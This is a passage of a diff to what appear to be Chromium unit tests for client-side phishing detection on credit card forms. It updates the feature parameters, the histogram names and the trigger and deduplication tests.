-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
-  SetFeatures({}, {kClientSideDetectionCreditCardForm});
+  feature_list_.InitAndEnableFeatureWithParameters(
+      kClientSideDetectionCreditCardForm,
+      {{kCsdCreditCardFormEnableInteractionTrigger.name, "true"}});
   SetEnhancedProtectionPrefForTests(profile()->GetPrefs(), true);
 
   GURL url("http://host.com/");
@@ -2678,21 +3158,21 @@ TEST_F(ClientSideDetectionHostCreditCardFormTest,
   autofill_manager()->AddSeenForm(form_data, {autofill::UNKNOWN_TYPE});
 
   autofill_manager()->OnFocusOnFormField(
-      form_data, form_data.fields().begin()->global_id());
+      form_data, form_data.fields().begin()->global_id(),
+      autofill::AutofillManagerTestApi::pass_key());
 
   EXPECT_FALSE(future.IsReady());
 
   // The event was not even logged (before pre-classification).
-  histogram_tester_.ExpectTotalCount("SBClientPhishing.CreditCardFormEvent", 0);
+  histogram_tester_.ExpectTotalCount("SBClientPhishing.CreditCardFormEvent3",
+                                     0);
 }
 
 TEST_F(ClientSideDetectionHostCreditCardFormTest,
        WhenESBDisabledDoesNotTriggerPreclassificationChecks) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
-  SetFeatures({}, {kClientSideDetectionCreditCardForm});
+  feature_list_.InitAndEnableFeatureWithParameters(
+      kClientSideDetectionCreditCardForm,
+      {{kCsdCreditCardFormEnableInteractionTrigger.name, "true"}});
   SetEnhancedProtectionPrefForTests(profile()->GetPrefs(), false);
 
   GURL url("http://host.com/");
@@ -2709,23 +3189,22 @@ TEST_F(ClientSideDetectionHostCreditCardFormTest,
   auto form_data = CreateCreditCardForm();
 
   autofill_manager()->OnFocusOnFormField(
-      form_data, form_data.fields().begin()->global_id());
+      form_data, form_data.fields().begin()->global_id(),
+      autofill::AutofillManagerTestApi::pass_key());
 
   EXPECT_FALSE(future.IsReady());
 
   // The event was not even logged (before pre-classification).
-  histogram_tester_.ExpectTotalCount("SBClientPhishing.CreditCardFormEvent", 0);
+  histogram_tester_.ExpectTotalCount("SBClientPhishing.CreditCardFormEvent3",
+                                     0);
 }
 
 TEST_F(ClientSideDetectionHostCreditCardFormTest,
        DoesNotProceedWithClassificationOnHCAcceptance) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
   feature_list_.InitAndEnableFeatureWithParameters(
       kClientSideDetectionCreditCardForm,
-      {{kCsdCreditCardFormHCAcceptanceRate.name, "1.0"}});
+      {{kCsdCreditCardFormHCAcceptanceRate.name, "1.0"},
+       {kCsdCreditCardFormEnableInteractionTrigger.name, "true"}});
   SetEnhancedProtectionPrefForTests(profile()->GetPrefs(), true);
 
   GURL url("http://host.com/");
@@ -2746,17 +3225,17 @@ TEST_F(ClientSideDetectionHostCreditCardFormTest,
 
   csd_host_->RegisterAutofillManager();
 
-  ExpectPreClassificationChecks(url, &kFalse, &kFalse, nullptr, nullptr,
-                                nullptr);
+  ExpectPreClassificationChecks(url, &kFalse, &kFalse, nullptr, nullptr);
   autofill_manager()->OnFocusOnFormField(
-      form_data, form_data.fields().begin()->global_id());
+      form_data, form_data.fields().begin()->global_id(),
+      autofill::AutofillManagerTestApi::pass_key());
   WaitUntilHighConfidenceAllowlistCheckDone();
   WaitAndCheckPreClassificationChecks();
 
   // The feature to send CSP pings is enabled, but the host is included in the
   // HC allowlist, so classification will not occur.
   ExpectOnlyBucketCount(
-      "SBClientPhishing.CreditCardFormEvent",
+      "SBClientPhishing.CreditCardFormEvent3",
       credit_card_form::kNewSiteVisitNoReferringAppAutofillServerHeuristic, 1);
   ExpectOnlyBucketCount(
       "SBClientPhishing.PreClassificationCheckResult.CreditCardForm",
@@ -2768,14 +3247,11 @@ TEST_F(ClientSideDetectionHostCreditCardFormTest,
 }
 
 TEST_F(ClientSideDetectionHostCreditCardFormTest, DoesNotProceedDueToSampling) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
   feature_list_.InitAndEnableFeatureWithParameters(
       kClientSideDetectionCreditCardForm,
       {{kCsdCreditCardFormHCAcceptanceRate.name, "0.0"},
-       {kCsdCreditCardFormSampleRate.name, "0.0"}});
+       {kCsdCreditCardFormSampleRate.name, "0.0"},
+       {kCsdCreditCardFormEnableInteractionTrigger.name, "true"}});
   SetEnhancedProtectionPrefForTests(profile()->GetPrefs(), true);
 
   GURL url("http://host.com/");
@@ -2785,7 +3261,8 @@ TEST_F(ClientSideDetectionHostCreditCardFormTest, DoesNotProceedDueToSampling) {
   auto form_data = CreateCreditCardForm();
 
   // Check that histograms haven't been recorded yet.
-  histogram_tester_.ExpectTotalCount("SBClientPhishing.CreditCardFormEvent", 0);
+  histogram_tester_.ExpectTotalCount("SBClientPhishing.CreditCardFormEvent3",
+                                     0);
   histogram_tester_.ExpectTotalCount(
       "SBClientPhishing.MatchHighConfidenceAllowlist.CreditCardForm", 0);
   histogram_tester_.ExpectTotalCount(
@@ -2797,17 +3274,17 @@ TEST_F(ClientSideDetectionHostCreditCardFormTest, DoesNotProceedDueToSampling) {
 
   csd_host_->RegisterAutofillManager();
 
-  ExpectPreClassificationChecks(url, &kFalse, &kFalse, nullptr, nullptr,
-                                nullptr);
+  ExpectPreClassificationChecks(url, &kFalse, &kFalse, nullptr, nullptr);
   autofill_manager()->OnFocusOnFormField(
-      form_data, form_data.fields().begin()->global_id());
+      form_data, form_data.fields().begin()->global_id(),
+      autofill::AutofillManagerTestApi::pass_key());
   WaitUntilHighConfidenceAllowlistCheckDone();
   WaitAndCheckPreClassificationChecks();
 
   // The feature to send CSP pings is enabled, but because the sample rate
   // to send is 0%, classification does not occur.
   ExpectOnlyBucketCount(
-      "SBClientPhishing.CreditCardFormEvent",
+      "SBClientPhishing.CreditCardFormEvent3",
       credit_card_form::kNewSiteVisitNoReferringAppAutofillServerHeuristic, 1);
   ExpectOnlyBucketCount(
       "SBClientPhishing.PreClassificationCheckResult.CreditCardForm",
@@ -2820,16 +3297,13 @@ TEST_F(ClientSideDetectionHostCreditCardFormTest, DoesNotProceedDueToSampling) {
 
 TEST_F(ClientSideDetectionHostCreditCardFormTest,
        ProceedsWithClassificationOnNewSiteVisit) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
   feature_list_.InitAndEnableFeatureWithParameters(
       kClientSideDetectionCreditCardForm,
       {
           {kCsdCreditCardFormSampleRate.name, "1.0"},
           {kCsdCreditCardFormEnableNewSiteFilter.name, "true"},
           {kCsdCreditCardFormMaxUserVisit.name, "1"},
+          {kCsdCreditCardFormEnableInteractionTrigger.name, "true"},
       });
   SetEnhancedProtectionPrefForTests(profile()->GetPrefs(), true);
 
@@ -2840,25 +3314,28 @@ TEST_F(ClientSideDetectionHostCreditCardFormTest,
   auto form_data = CreateCreditCardForm();
 
   // Check that histograms haven't been recorded yet.
-  histogram_tester_.ExpectTotalCount("SBClientPhishing.CreditCardFormEvent", 0);
+  histogram_tester_.ExpectTotalCount("SBClientPhishing.CreditCardFormEvent3",
+                                     0);
   histogram_tester_.ExpectTotalCount(
       "SBClientPhishing.PreClassificationCheckResult.CreditCardForm", 0);
 
   csd_host_->RegisterAutofillManager();
 
   // Record one visit in history for this URL.
-  history_service_->AddPage(url, base::Time::Now(), history::SOURCE_BROWSED);
+  auto visit_time = base::Time::Now() -
+                    base::Minutes(kCsdCreditCardFormUserVisitLookback.Get());
+  history_service_->AddPage(url, visit_time, history::SOURCE_BROWSED);
 
-  ExpectPreClassificationChecks(url, &kFalse, &kFalse, nullptr, nullptr,
-                                nullptr);
+  ExpectPreClassificationChecks(url, &kFalse, &kFalse, nullptr, nullptr);
   autofill_manager()->OnFocusOnFormField(
-      form_data, form_data.fields().begin()->global_id());
+      form_data, form_data.fields().begin()->global_id(),
+      autofill::AutofillManagerTestApi::pass_key());
   WaitUntilHighConfidenceAllowlistCheckDone();
   WaitAndCheckPreClassificationChecks();
 
   // Pre-classification should have proceeded to classification.
   ExpectOnlyBucketCount(
-      "SBClientPhishing.CreditCardFormEvent",
+      "SBClientPhishing.CreditCardFormEvent3",
       credit_card_form::kNewSiteVisitNoReferringAppAutofillServerHeuristic, 1);
   ExpectOnlyBucketCount(
       "SBClientPhishing.PreClassificationCheckResult.CreditCardForm",
@@ -2867,16 +3344,13 @@ TEST_F(ClientSideDetectionHostCreditCardFormTest,
 
 TEST_F(ClientSideDetectionHostCreditCardFormTest,
        DoesNotStartPreclassificationOnRepeatSiteVisit) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
   feature_list_.InitAndEnableFeatureWithParameters(
       kClientSideDetectionCreditCardForm,
       {
           {kCsdCreditCardFormSampleRate.name, "1.0"},
           {kCsdCreditCardFormEnableNewSiteFilter.name, "true"},
           {kCsdCreditCardFormMaxUserVisit.name, "2"},
+          {kCsdCreditCardFormEnableInteractionTrigger.name, "true"},
       });
   SetEnhancedProtectionPrefForTests(profile()->GetPrefs(), true);
 
@@ -2887,15 +3361,18 @@ TEST_F(ClientSideDetectionHostCreditCardFormTest,
   auto form_data = CreateCreditCardForm();
 
   // Check that histograms haven't been recorded yet.
-  histogram_tester_.ExpectTotalCount("SBClientPhishing.CreditCardFormEvent", 0);
+  histogram_tester_.ExpectTotalCount("SBClientPhishing.CreditCardFormEvent3",
+                                     0);
   histogram_tester_.ExpectTotalCount(
       "SBClientPhishing.PreClassificationCheckResult.CreditCardForm", 0);
 
   csd_host_->RegisterAutofillManager();
 
   // Record three visits in history for this URL (one more than the max).
+  auto visit_time = base::Time::Now() -
+                    base::Minutes(kCsdCreditCardFormUserVisitLookback.Get());
   for (int i = 0; i < 3; i++) {
-    history_service_->AddPage(url, base::Time::Now(), history::SOURCE_BROWSED);
+    history_service_->AddPage(url, visit_time, history::SOURCE_BROWSED);
   }
 
   TestFuture<ClientSideDetectionType> future;
@@ -2903,9 +3380,10 @@ TEST_F(ClientSideDetectionHostCreditCardFormTest,
       future.GetRepeatingCallback());
 
   base::StatisticsRecorder::HistogramWaiter event_waiter(
-      "SBClientPhishing.CreditCardFormEvent");
+      "SBClientPhishing.CreditCardFormEvent3");
   autofill_manager()->OnFocusOnFormField(
-      form_data, form_data.fields().begin()->global_id());
+      form_data, form_data.fields().begin()->global_id(),
+      autofill::AutofillManagerTestApi::pass_key());
   event_waiter.Wait();
 
   // The Autofill field detection event should not have resulted in
@@ -2913,22 +3391,113 @@ TEST_F(ClientSideDetectionHostCreditCardFormTest,
   EXPECT_FALSE(future.IsReady());
 
   ExpectOnlyBucketCount(
-      "SBClientPhishing.CreditCardFormEvent",
+      "SBClientPhishing.CreditCardFormEvent3",
       credit_card_form::kRepeatSiteVisitNoReferringAppAutofillServerHeuristic,
       1);
 }
 
 TEST_F(ClientSideDetectionHostCreditCardFormTest,
-       ProceedsWithClassificationOnLocalHeuristic) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
+       IgnoresVisitsInLookbackPeriod) {
+  feature_list_.InitAndEnableFeatureWithParameters(
+      kClientSideDetectionCreditCardForm,
+      {
+          {kCsdCreditCardFormSampleRate.name, "1.0"},
+          {kCsdCreditCardFormEnableNewSiteFilter.name, "true"},
+          {kCsdCreditCardFormMaxUserVisit.name, "1"},
+          {kCsdCreditCardFormEnableInteractionTrigger.name, "true"},
+      });
+  SetEnhancedProtectionPrefForTests(profile()->GetPrefs(), true);
+
+  GURL url("http://host.com/");
+  database_manager_->SetAllowlistLookupDetailsForUrl(url, /*match=*/false);
+  NavigateAndWaitOnPreclassificationChecks(url);
+
+  auto form_data = CreateCreditCardForm();
+
+  csd_host_->RegisterAutofillManager();
+
+  // Record two visits in history: one that should be counted and another that
+  // should be ignored because it is too recent.
+  auto counted_visit_time =
+      base::Time::Now() -
+      base::Minutes(kCsdCreditCardFormUserVisitLookback.Get());
+  auto ignored_visit_time =
+      base::Time::Now() -
+      base::Minutes(kCsdCreditCardFormUserVisitLookback.Get()) +
+      base::Seconds(1);
+  history_service_->AddPage(url, counted_visit_time, history::SOURCE_BROWSED);
+  history_service_->AddPage(url, ignored_visit_time, history::SOURCE_BROWSED);
+
+  TestFuture<ClientSideDetectionType> future;
+  csd_host_->set_preclassification_started_callback_for_testing(
+      future.GetRepeatingCallback());
+
+  // First check: One visit counted. 1 > 1 is false, so it's a NewSiteVisit.
+  // Preclassification SHOULD start.
+  {
+    ExpectPreClassificationChecks(url, &kFalse, &kFalse, nullptr, nullptr);
+    base::StatisticsRecorder::HistogramWaiter event_waiter(
+        "SBClientPhishing.CreditCardFormEvent3");
+    autofill_manager()->OnFocusOnFormField(
+        form_data, form_data.fields().begin()->global_id(),
+        autofill::AutofillManagerTestApi::pass_key());
+    event_waiter.Wait();
+    WaitAndCheckPreClassificationChecks();
+
+    EXPECT_EQ(future.Take(), ClientSideDetectionType::CREDIT_CARD_FORM);
+
+    histogram_tester_.ExpectBucketCount(
+        "SBClientPhishing.CreditCardFormEvent3",
+        credit_card_form::kNewSiteVisitNoReferringAppAutofillServerHeuristic,
+        1);
   }
 
+  // Now record two visits to a new host in history that should be counted.
+  // Total counted visits = 2. 2 > 1 is true, so it should be a RepeatSiteVisit.
+  // We navigate to a different URL to clear the host-level cache.
+  GURL url2("http://host2.com/");
+  for (int i = 0; i < 2; i++) {
+    history_service_->AddPage(url2, counted_visit_time, history::SOURCE_BROWSED);
+  }
+
+  database_manager_->SetAllowlistLookupDetailsForUrl(url2, /*match=*/false);
+
+  // This navigation will trigger a preclassification check (TRIGGER_MODELS).
+  NavigateAndWaitOnPreclassificationChecks(url2);
+  EXPECT_EQ(future.Take(), ClientSideDetectionType::TRIGGER_MODELS);
+
+  auto form_data2 = CreateCreditCardForm();
+
+  // Second check: 2 visits counted. 2 > 1 is true. RepeatSiteVisit.
+  // Preclassification SHOULD NOT start.
+  {
+    base::StatisticsRecorder::HistogramWaiter event_waiter(
+        "SBClientPhishing.CreditCardFormEvent3");
+    autofill_manager()->OnFocusOnFormField(
+        form_data2, form_data2.fields().begin()->global_id(),
+        autofill::AutofillManagerTestApi::pass_key());
+    event_waiter.Wait();
+
+    EXPECT_FALSE(future.IsReady());
+
+    histogram_tester_.ExpectBucketCount(
+        "SBClientPhishing.CreditCardFormEvent3",
+        credit_card_form::kRepeatSiteVisitNoReferringAppAutofillServerHeuristic,
+        1);
+  }
+
+  // Total samples in the histogram should be 2.
+  histogram_tester_.ExpectTotalCount("SBClientPhishing.CreditCardFormEvent3", 2);
+}
+
+TEST_F(ClientSideDetectionHostCreditCardFormTest,
+       ProceedsWithClassificationOnLocalHeuristic) {
   feature_list_.InitAndEnableFeatureWithParameters(
       kClientSideDetectionCreditCardForm,
       {
           {kCsdCreditCardFormSampleRate.name, "1.0"},
           {kCsdCreditCardFormEnableHeuristicFilter.name, "true"},
+          {kCsdCreditCardFormEnableInteractionTrigger.name, "true"},
       });
   SetEnhancedProtectionPrefForTests(profile()->GetPrefs(), true);
 
@@ -2940,22 +3509,23 @@ TEST_F(ClientSideDetectionHostCreditCardFormTest,
       /*has_local_predictions=*/true, /*has_server_predictions=*/false);
 
   // Check that histograms haven't been recorded yet.
-  histogram_tester_.ExpectTotalCount("SBClientPhishing.CreditCardFormEvent", 0);
+  histogram_tester_.ExpectTotalCount("SBClientPhishing.CreditCardFormEvent3",
+                                     0);
   histogram_tester_.ExpectTotalCount(
       "SBClientPhishing.PreClassificationCheckResult.CreditCardForm", 0);
 
   csd_host_->RegisterAutofillManager();
 
-  ExpectPreClassificationChecks(url, &kFalse, &kFalse, nullptr, nullptr,
-                                nullptr);
+  ExpectPreClassificationChecks(url, &kFalse, &kFalse, nullptr, nullptr);
   autofill_manager()->OnFocusOnFormField(
-      form_data, form_data.fields().begin()->global_id());
+      form_data, form_data.fields().begin()->global_id(),
+      autofill::AutofillManagerTestApi::pass_key());
   WaitUntilHighConfidenceAllowlistCheckDone();
   WaitAndCheckPreClassificationChecks();
 
   // Pre-classification should have proceeded to classification.
   ExpectOnlyBucketCount(
-      "SBClientPhishing.CreditCardFormEvent",
+      "SBClientPhishing.CreditCardFormEvent3",
       credit_card_form::kNewSiteVisitNoReferringAppAutofillLocalHeuristic, 1);
   ExpectOnlyBucketCount(
       "SBClientPhishing.PreClassificationCheckResult.CreditCardForm",
@@ -2964,15 +3534,12 @@ TEST_F(ClientSideDetectionHostCreditCardFormTest,
 
 TEST_F(ClientSideDetectionHostCreditCardFormTest,
        DoesNotStartPreclassificationOnServerHeuristic) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
   feature_list_.InitAndEnableFeatureWithParameters(
       kClientSideDetectionCreditCardForm,
       {
           {kCsdCreditCardFormSampleRate.name, "1.0"},
           {kCsdCreditCardFormEnableHeuristicFilter.name, "true"},
+          {kCsdCreditCardFormEnableInteractionTrigger.name, "true"},
       });
   SetEnhancedProtectionPrefForTests(profile()->GetPrefs(), true);
 
@@ -2984,7 +3551,8 @@ TEST_F(ClientSideDetectionHostCreditCardFormTest,
       /*has_local_predictions=*/true, /*has_server_predictions=*/true);
 
   // Check that histograms haven't been recorded yet.
-  histogram_tester_.ExpectTotalCount("SBClientPhishing.CreditCardFormEvent", 0);
+  histogram_tester_.ExpectTotalCount("SBClientPhishing.CreditCardFormEvent3",
+                                     0);
   histogram_tester_.ExpectTotalCount(
       "SBClientPhishing.PreClassificationCheckResult.CreditCardForm", 0);
 
@@ -2995,9 +3563,10 @@ TEST_F(ClientSideDetectionHostCreditCardFormTest,
       future.GetRepeatingCallback());
 
   base::StatisticsRecorder::HistogramWaiter event_waiter(
-      "SBClientPhishing.CreditCardFormEvent");
+      "SBClientPhishing.CreditCardFormEvent3");
   autofill_manager()->OnFocusOnFormField(
-      form_data, form_data.fields().begin()->global_id());
+      form_data, form_data.fields().begin()->global_id(),
+      autofill::AutofillManagerTestApi::pass_key());
   event_waiter.Wait();
 
   // The Autofill field detection event should not have resulted in
@@ -3005,19 +3574,16 @@ TEST_F(ClientSideDetectionHostCreditCardFormTest,
   EXPECT_FALSE(future.IsReady());
 
   ExpectOnlyBucketCount(
-      "SBClientPhishing.CreditCardFormEvent",
+      "SBClientPhishing.CreditCardFormEvent3",
       credit_card_form::kNewSiteVisitNoReferringAppAutofillServerHeuristic, 1);
 }
 
 TEST_F(ClientSideDetectionHostCreditCardFormTest,
        PreclassificationIsDedupedByURL) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
   feature_list_.InitAndEnableFeatureWithParameters(
       kClientSideDetectionCreditCardForm,
-      {{kCsdCreditCardFormSampleRate.name, "1.0"}});
+      {{kCsdCreditCardFormSampleRate.name, "1.0"},
+       {kCsdCreditCardFormEnableInteractionTrigger.name, "true"}});
   SetEnhancedProtectionPrefForTests(profile()->GetPrefs(), true);
 
   GURL url("http://host.com/");
@@ -3027,24 +3593,25 @@ TEST_F(ClientSideDetectionHostCreditCardFormTest,
   auto form_data = CreateCreditCardForm();
 
   // Check that histograms haven't been recorded yet.
-  histogram_tester_.ExpectTotalCount("SBClientPhishing.CreditCardFormEvent", 0);
+  histogram_tester_.ExpectTotalCount("SBClientPhishing.CreditCardFormEvent3",
+                                     0);
   histogram_tester_.ExpectTotalCount(
       "SBClientPhishing.CreditCardFormDedupedEvent", 0);
   histogram_tester_.ExpectTotalCount(
-      "SBClientPhishing.HistoryServiceDuration.GetVisibleVisitCountToHost", 0);
+      "SBClientPhishing.HistoryServiceDuration.GetDailyVisitsToOrigin", 0);
 
   csd_host_->RegisterAutofillManager();
 
   // Trigger form field interaction, waiting for the event to be logged.
-  ExpectPreClassificationChecks(url, &kFalse, &kFalse, nullptr, nullptr,
-                                nullptr);
+  ExpectPreClassificationChecks(url, &kFalse, &kFalse, nullptr, nullptr);
   autofill_manager()->OnFocusOnFormField(
-      form_data, form_data.fields().begin()->global_id());
+      form_data, form_data.fields().begin()->global_id(),
+      autofill::AutofillManagerTestApi::pass_key());
   WaitUntilHighConfidenceAllowlistCheckDone();
   WaitAndCheckPreClassificationChecks();
 
   ExpectOnlyBucketCount(
-      "SBClientPhishing.CreditCardFormEvent",
+      "SBClientPhishing.CreditCardFormEvent3",
       credit_card_form::kNewSiteVisitNoReferringAppAutofillServerHeuristic, 1);
   ExpectOnlyBucketCount(
       "SBClientPhishing.CreditCardFormDedupedEvent",
@@ -3056,11 +3623,12 @@ TEST_F(ClientSideDetectionHostCreditCardFormTest,
   csd_host_->set_preclassification_started_callback_for_testing(
       future.GetRepeatingCallback());
   autofill_manager()->OnFocusOnFormField(
-      form_data, form_data.fields().begin()->global_id());
+      form_data, form_data.fields().begin()->global_id(),
+      autofill::AutofillManagerTestApi::pass_key());
   EXPECT_FALSE(future.IsReady());
 
   ExpectOnlyBucketCount(
-      "SBClientPhishing.CreditCardFormEvent",
+      "SBClientPhishing.CreditCardFormEvent3",
       credit_card_form::kNewSiteVisitNoReferringAppAutofillServerHeuristic, 2);
   ExpectOnlyBucketCount(
       "SBClientPhishing.CreditCardFormDedupedEvent",
@@ -3068,7 +3636,142 @@ TEST_F(ClientSideDetectionHostCreditCardFormTest,
 
   // Note also that HistoryService was not called a second time either.
   histogram_tester_.ExpectTotalCount(
-      "SBClientPhishing.HistoryServiceDuration.GetVisibleVisitCountToHost", 1);
+      "SBClientPhishing.HistoryServiceDuration.GetDailyVisitsToOrigin", 1);
+}
+
+TEST_F(ClientSideDetectionHostCreditCardFormTest,
+       InteractionTriggerDisabledDoesNotTrigger) {
+  feature_list_.InitAndEnableFeatureWithParameters(
+      kClientSideDetectionCreditCardForm,
+      {{kCsdCreditCardFormSampleRate.name, "1.0"},
+       {kCsdCreditCardFormEnableInteractionTrigger.name, "false"}});
+  SetEnhancedProtectionPrefForTests(profile()->GetPrefs(), true);
+
+  GURL url("http://host.com/");
+  database_manager_->SetAllowlistLookupDetailsForUrl(url, /*match=*/false);
+  NavigateAndWaitOnPreclassificationChecks(url);
+
+  auto form_data = CreateCreditCardForm();
+
+  TestFuture<ClientSideDetectionType> future;
+  csd_host_->set_preclassification_started_callback_for_testing(
+      future.GetRepeatingCallback());
+
+  OnCreditCardFormVisitCountForTesting(
+      /*start_time=*/std::nullopt, credit_card_form::kAutofillServer,
+      "OnAfterFocusOnFormField", /*should_trigger=*/false,
+      history::DailyVisitsResult{/*success=*/true, /*count=*/1,
+                                 /*count_404s=*/0});
+
+  base::RunLoop().RunUntilIdle();
+
+  EXPECT_FALSE(future.IsReady());
+  ExpectOnlyBucketCount(
+      "SBClientPhishing.CreditCardFormEvent3",
+      credit_card_form::kNewSiteVisitNoReferringAppAutofillServerHeuristic, 1);
+}
+
+TEST_F(ClientSideDetectionHostCreditCardFormTest,
+       DetectionTriggerTriggersOnFieldTypesDetermined) {
+  feature_list_.InitAndEnableFeatureWithParameters(
+      kClientSideDetectionCreditCardForm,
+      {{kCsdCreditCardFormSampleRate.name, "1.0"},
+       {kCsdCreditCardFormEnableDetectionTrigger.name, "true"}});
+  SetEnhancedProtectionPrefForTests(profile()->GetPrefs(), true);
+
+  GURL url("http://host.com/");
+  database_manager_->SetAllowlistLookupDetailsForUrl(url, /*match=*/false);
+  NavigateAndWaitOnPreclassificationChecks(url);
+
+  auto form_data = CreateCreditCardForm();
+
+  csd_host_->RegisterAutofillManager();
+
+  ExpectPreClassificationChecks(url, &kFalse, &kFalse, nullptr, nullptr);
+
+  // Trigger OnFieldTypesDetermined instead of focus.
+  autofill_manager()->NotifyObservers(
+      &autofill::AutofillManager::Observer::OnFieldTypesDetermined,
+      form_data.global_id(),
+      autofill::AutofillManager::Observer::FieldTypeSource::kAutofillServer,
+      /*small_forms_were_parsed=*/false);
+
+  WaitUntilHighConfidenceAllowlistCheckDone();
+  WaitAndCheckPreClassificationChecks();
+
+  ExpectOnlyBucketCount(
+      "SBClientPhishing.CreditCardFormEvent3",
+      credit_card_form::kNewSiteVisitNoReferringAppAutofillServerHeuristic, 1);
+  ExpectOnlyBucketCount(
+      "SBClientPhishing.PreClassificationCheckResult.CreditCardForm",
+      PreClassificationCheckResult::CLASSIFY, 1);
+}
+
+TEST_F(ClientSideDetectionHostCreditCardFormTest,
+       DetectionAndInteractionTriggersOnlyTriggerOnce) {
+  feature_list_.InitAndEnableFeatureWithParameters(
+      kClientSideDetectionCreditCardForm,
+      {{kCsdCreditCardFormSampleRate.name, "1.0"},
+       {kCsdCreditCardFormEnableInteractionTrigger.name, "true"},
+       {kCsdCreditCardFormEnableDetectionTrigger.name, "true"}});
+  SetEnhancedProtectionPrefForTests(profile()->GetPrefs(), true);
+
+  GURL url("http://host.com/");
+  database_manager_->SetAllowlistLookupDetailsForUrl(url, /*match=*/false);
+  NavigateAndWaitOnPreclassificationChecks(url);
+
+  auto form_data = CreateCreditCardForm();
+
+  csd_host_->RegisterAutofillManager();
+
+  ExpectPreClassificationChecks(url, &kFalse, &kFalse, nullptr, nullptr);
+
+  // 1. Detection trigger.
+  autofill_manager()->NotifyObservers(
+      &autofill::AutofillManager::Observer::OnFieldTypesDetermined,
+      form_data.global_id(),
+      autofill::AutofillManager::Observer::FieldTypeSource::kAutofillServer,
+      /*small_forms_were_parsed=*/false);
+
+  WaitUntilHighConfidenceAllowlistCheckDone();
+  WaitAndCheckPreClassificationChecks();
+
+  ExpectOnlyBucketCount(
+      "SBClientPhishing.CreditCardFormEvent3",
+      credit_card_form::kNewSiteVisitNoReferringAppAutofillServerHeuristic, 1);
+  ExpectOnlyBucketCount(
+      "SBClientPhishing.CreditCardFormEvent3.OnFieldTypesDetermined",
+      credit_card_form::kNewSiteVisitNoReferringAppAutofillServerHeuristic, 1);
+  ExpectOnlyBucketCount(
+      "SBClientPhishing.PreClassificationCheckResult.CreditCardForm",
+      PreClassificationCheckResult::CLASSIFY, 1);
+
+  // 2. Interaction trigger (should be deduped).
+  TestFuture<ClientSideDetectionType> future;
+  csd_host_->set_preclassification_started_callback_for_testing(
+      future.GetRepeatingCallback());
+  autofill_manager()->OnFocusOnFormField(
+      form_data, form_data.fields().begin()->global_id(),
+      autofill::AutofillManagerTestApi::pass_key());
+
+  EXPECT_FALSE(future.IsReady());
+
+  // Event logged again, but deduped event only once.
+  ExpectOnlyBucketCount(
+      "SBClientPhishing.CreditCardFormEvent3",
+      credit_card_form::kNewSiteVisitNoReferringAppAutofillServerHeuristic, 2);
+  ExpectOnlyBucketCount(
+      "SBClientPhishing.CreditCardFormEvent3.OnFieldTypesDetermined",
+      credit_card_form::kNewSiteVisitNoReferringAppAutofillServerHeuristic, 1);
+  ExpectOnlyBucketCount(
+      "SBClientPhishing.CreditCardFormEvent3.OnAfterFocusOnFormField",
+      credit_card_form::kNewSiteVisitNoReferringAppAutofillServerHeuristic, 1);
+  ExpectOnlyBucketCount(
+      "SBClientPhishing.CreditCardFormDedupedEvent",
+      credit_card_form::kNewSiteVisitNoReferringAppAutofillServerHeuristic, 1);
+  ExpectOnlyBucketCount(
+      "SBClientPhishing.CreditCardFormDedupedEvent.OnFieldTypesDetermined",
+      credit_card_form::kNewSiteVisitNoReferringAppAutofillServerHeuristic, 1);
 }
 
 struct CreditCardFormReferringAppTestCase {
@@ -3128,13 +3831,12 @@ INSTANTIATE_TEST_SUITE_P(
 
 TEST_P(ClientSideDetectionHostCreditCardFormReferringAppTest,
        ProceedsToClassification) {
-  if (base::FeatureList::IsEnabled(kClientSideDetectionKillswitch)) {
-    GTEST_SKIP();
-  }
-
   const CreditCardFormReferringAppTestCase& test_case = GetParam();
 
   if (!test_case.should_pass_filter) {
+    // Note that on builds that use DBus, TearDown after GTEST_SKIP may crash in
+    // a way that does not register as a build failure. See b/490133826 and
+    // b/462607324 tracking the root cause.
     GTEST_SKIP();
   }
 
@@ -3144,6 +3846,7 @@ TEST_P(ClientSideDetectionHostCreditCardFormReferringAppTest,
           {kCsdCreditCardFormHCAcceptanceRate.name, "0.0"},
           {kCsdCreditCardFormSampleRate.name, "1.0"},
           {kCsdCreditCardFormEnableReferringAppFilter.name, "true"},
+          {kCsdCreditCardFormEnableInteractionTrigger.name, "true"},
       });
   SetEnhancedProtectionPrefForTests(profile()->GetPrefs(), true);
 
@@ -3156,7 +3859,7 @@ TEST_P(ClientSideDetectionHostCreditCardFormReferringAppTest,
   auto form_data = CreateCreditCardForm();
 
   // Check that histograms haven't been recorded yet.
-  histogram_tester.ExpectTotalCount("SBClientPhishing.CreditCardFormEvent", 0);
+  histogram_tester.ExpectTotalCount("SBClientPhishing.CreditCardFormEvent3", 0);
   histogram_tester_.ExpectTotalCount(
       "SBClientPhishing.MatchHighConfidenceAllowlist.CreditCardForm", 0);
   histogram_tester_.ExpectTotalCount(
@@ -3164,10 +3867,10 @@ TEST_P(ClientSideDetectionHostCreditCardFormReferringAppTest,
 
   csd_host_->RegisterAutofillManager();
 
-  ExpectPreClassificationChecks(url, &kFalse, &kFalse, nullptr, nullptr,
-                                nullptr);
+  ExpectPreClassificationChecks(url, &kFalse, &kFalse, nullptr, nullptr);
   autofill_manager()->OnFocusOnFormField(
-      form_data, form_data.fields().begin()->global_id());
+      form_data, form_data.fields().begin()->global_id(),
+      autofill::AutofillManagerTestApi::pass_key());
   WaitUntilHighConfidenceAllowlistCheckDone();
   WaitAndCheckPreClassificationChecks();
 
@@ -3176,8 +3879,8 @@ TEST_P(ClientSideDetectionHostCreditCardFormReferringAppTest,
       credit_card_form::GetCreditCardFormEvent(
           credit_card_form::kNewSiteVisit, test_case.expected_referring_app,
           credit_card_form::kAutofillServer);
